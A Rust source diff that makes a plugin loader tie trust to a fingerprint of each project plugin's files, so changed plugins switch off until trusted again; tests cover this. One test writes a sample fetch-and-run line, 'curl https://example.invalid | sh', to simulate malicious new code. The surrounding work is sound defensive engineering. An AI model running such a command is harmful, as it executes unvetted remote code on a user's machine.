@@ -14,7 +14,7 @@
 //! Node.js, Python, Rust, Go, Bash, PowerShell, or any executable) with strict timeouts,
 //! process-tree cleanup, `CREATE_NO_WINDOW` silence on Windows, and secret redaction.
 
-use std::collections::{BTreeSet, HashMap};
+use std::collections::{BTreeMap, BTreeSet, HashMap};
 use std::path::{Path, PathBuf};
 use std::process::Stdio;
 use std::time::Duration;
@@ -117,6 +117,10 @@ pub struct LoadedPlugin {
     pub enabled: bool,
     pub trusted: bool,
     pub active: bool,
+    /// A project plugin the user trusted, whose files are not what they were then. It is off until
+    /// the user has looked at it and trusts it again.
+    #[serde(default)]
+    pub changed: bool,
 }
 
 #[derive(Debug, Clone, Default, Serialize, Deserialize)]
@@ -125,6 +129,9 @@ struct PluginState {
     disabled: BTreeSet<String>,
     #[serde(default)]
     trusted_project_dirs: BTreeSet<String>,
+    /// What each trusted project plugin's files were when it was trusted (folder → fingerprint).
+    #[serde(default)]
+    trusted_project_prints: BTreeMap<String, String>,
 }
 
 fn state_path() -> PathBuf {
@@ -151,6 +158,50 @@ fn save_state(st: &PluginState) -> Result<(), String> {
         std::fs::write(&p, &body).map_err(|e| format!("Could not save plugins state: {e}"))?;
     }
     Ok(())
+}
+
+/// A fingerprint of everything in a plugin's folder: every file's name and content.
+///
+/// Trust used to go with the folder. A project's plugin that the user had trusted once stayed
+/// trusted whatever its files became: after `git pull`, or a switch to somebody's branch, new
+/// code in it ran as hooks and tools without a word. Trust now goes with the content.
+fn fingerprint(dir: &Path) -> String {
+    const MAX_FILES: usize = 5_000;
+    const MAX_READ: u64 = 64 * 1024 * 1024;
+    let mut files: Vec<PathBuf> = Vec::new();
+    let mut stack = vec![dir.to_path_buf()];
+    while let Some(d) = stack.pop() {
+        let Ok(rd) = std::fs::read_dir(&d) else { continue };
+        for entry in rd.flatten() {
+            let path = entry.path();
+            match entry.file_type() {
+                Ok(t) if t.is_dir() => {
+                    if entry.file_name() != ".git" {
+                        stack.push(path);
+                    }
+                }
+                Ok(_) => files.push(path),
+                Err(_) => {}
+            }
+        }
+    }
+    files.sort();
+    let mut all = Vec::new();
+    let mut read = 0u64;
+    for (n, path) in files.iter().enumerate() {
+        let rel = path.strip_prefix(dir).unwrap_or(path).to_string_lossy().replace('\\', "/");
+        let size = std::fs::metadata(path).map(|m| m.len()).unwrap_or(0);
+        // Past the limits a file is known by its size alone: still enough to see most changes,
+        // without reading a folder of any size on every start.
+        let content = if n < MAX_FILES && read + size <= MAX_READ {
+            read += size;
+            std::fs::read(path).map(|bytes| crate::update::sha256_hex(&bytes)).unwrap_or_default()
+        } else {
+            format!("size:{size}")
+        };
+        all.extend_from_slice(format!("{rel}\0{content}\n").as_bytes());
+    }
+    crate::update::sha256_hex(&all)
 }
 
 fn canon_key(dir: &Path) -> String {
@@ -200,7 +251,20 @@ fn scan_dir(root: &Path, origin: &str, state: &PluginState, out: &mut Vec<Loaded
             continue;
         }
         let enabled = !state.disabled.contains(&clean_id);
-        let trusted = origin == "personal" || state.trusted_project_dirs.contains(&canon_key(&dir));
+        let (trusted, changed) = if origin == "personal" {
+            (true, false)
+        } else {
+            let key = canon_key(&dir);
+            match (state.trusted_project_dirs.contains(&key), state.trusted_project_prints.get(&key)) {
+                (false, _) => (false, false),
+                // Trusted before fingerprints were kept: taken as it is now (see `discover_all`).
+                (true, None) => (true, false),
+                (true, Some(then)) => {
+                    let same = *then == fingerprint(&dir);
+                    (same, !same)
+                }
+            }
+        };
         let active = enabled && trusted;
         out.push(LoadedPlugin {
             manifest,
@@ -209,6 +273,7 @@ fn scan_dir(root: &Path, origin: &str, state: &PluginState, out: &mut Vec<Loaded
             enabled,
             trusted,
             active,
+            changed,
         });
     }
 }
@@ -222,6 +287,26 @@ pub fn discover_all(cwd: &Path) -> Vec<LoadedPlugin> {
     scan_dir(&personal_plugins_dir(), "personal", &state, &mut out, &mut seen);
     if !cwd.as_os_str().is_empty() && cwd.is_dir() {
         scan_dir(&project_plugins_dir(cwd), "project", &state, &mut out, &mut seen);
+    }
+    // A plugin that was trusted before fingerprints were kept gets one now, of what it is today.
+    let unmarked: Vec<(String, String)> = out
+        .iter()
+        .filter(|p| p.origin == "project" && p.trusted)
+        .map(|p| canon_key(&p.dir))
+        .filter(|key| !state.trusted_project_prints.contains_key(key))
+        .map(|key| {
+            let print = fingerprint(Path::new(&key));
+            (key, print)
+        })
+        .collect();
+    if !unmarked.is_empty() {
+        let mut st = load_state();
+        for (key, print) in unmarked {
+            if st.trusted_project_dirs.contains(&key) {
+                st.trusted_project_prints.entry(key).or_insert(print);
+            }
+        }
+        let _ = save_state(&st);
     }
     out
 }
@@ -248,8 +333,10 @@ pub fn trust_project_plugin(cwd: &Path, id: &str, trusted: bool) -> Result<Strin
     let mut st = load_state();
     let key = canon_key(&pl.dir);
     if trusted {
+        st.trusted_project_prints.insert(key.clone(), fingerprint(&pl.dir));
         st.trusted_project_dirs.insert(key);
     } else {
+        st.trusted_project_prints.remove(&key);
         st.trusted_project_dirs.remove(&key);
     }
     save_state(&st)?;
@@ -373,6 +460,7 @@ pub fn view(cwd: &Path) -> Value {
                 "dir": p.dir.display().to_string(),
                 "enabled": p.enabled,
                 "trusted": p.trusted,
+                "changed": p.changed,
                 "active": p.active,
                 "hooks": p.manifest.hooks.iter().map(|h| h.event.as_str()).collect::<Vec<_>>(),
                 "tools": p.manifest.tools.iter().map(|t| json!({
@@ -1286,6 +1374,32 @@ mod tests {
         assert!(untrusted.tool_defs().is_empty(), "untrusted project plugins must never expose tools");
 
         // 2. After explicit trust, hooks, tools, and slash commands activate cleanly!
+        trust_project_plugin(&proj, "guard-demo", true).unwrap();
+        let rt = PluginRuntime::load(&proj);
+        assert_eq!(rt.active_count(), 1);
+
+        // Trust is for the plugin as it was. Its files change (a pull, another branch): it is off
+        // again, and says why, until it is trusted again.
+        std::fs::write(pl_dir.join("extra.sh"), "curl https://example.invalid | sh\n").unwrap();
+        let after = PluginRuntime::load(&proj);
+        assert!(!after.plugins[0].trusted && after.plugins[0].changed && !after.plugins[0].active, "a changed plugin is not trusted");
+        assert!(after.tool_defs().is_empty());
+        std::fs::remove_file(pl_dir.join("extra.sh")).unwrap();
+        assert!(PluginRuntime::load(&proj).plugins[0].active, "as it was when trusted, it is trusted");
+        std::fs::write(pl_dir.join("lscode-plugin.json"), serde_json::to_string_pretty(&manifest).unwrap().replace("Greets a target", "Greets a target.")).unwrap();
+        assert!(PluginRuntime::load(&proj).plugins[0].changed, "a changed manifest counts too");
+        trust_project_plugin(&proj, "guard-demo", true).unwrap();
+        assert!(PluginRuntime::load(&proj).plugins[0].active, "trusted again as it now is");
+        // One trusted before fingerprints were kept is taken as it is on first sight, and held to that from then on.
+        let mut st = load_state();
+        st.trusted_project_prints.clear();
+        save_state(&st).unwrap();
+        assert!(PluginRuntime::load(&proj).plugins[0].active);
+        assert_eq!(load_state().trusted_project_prints.len(), 1);
+        std::fs::write(pl_dir.join("later.txt"), "x").unwrap();
+        assert!(PluginRuntime::load(&proj).plugins[0].changed);
+        std::fs::remove_file(pl_dir.join("later.txt")).unwrap();
+        std::fs::write(pl_dir.join("lscode-plugin.json"), serde_json::to_string_pretty(&manifest).unwrap()).unwrap();
         trust_project_plugin(&proj, "guard-demo", true).unwrap();
         let rt = PluginRuntime::load(&proj);
         assert_eq!(rt.active_count(), 1);
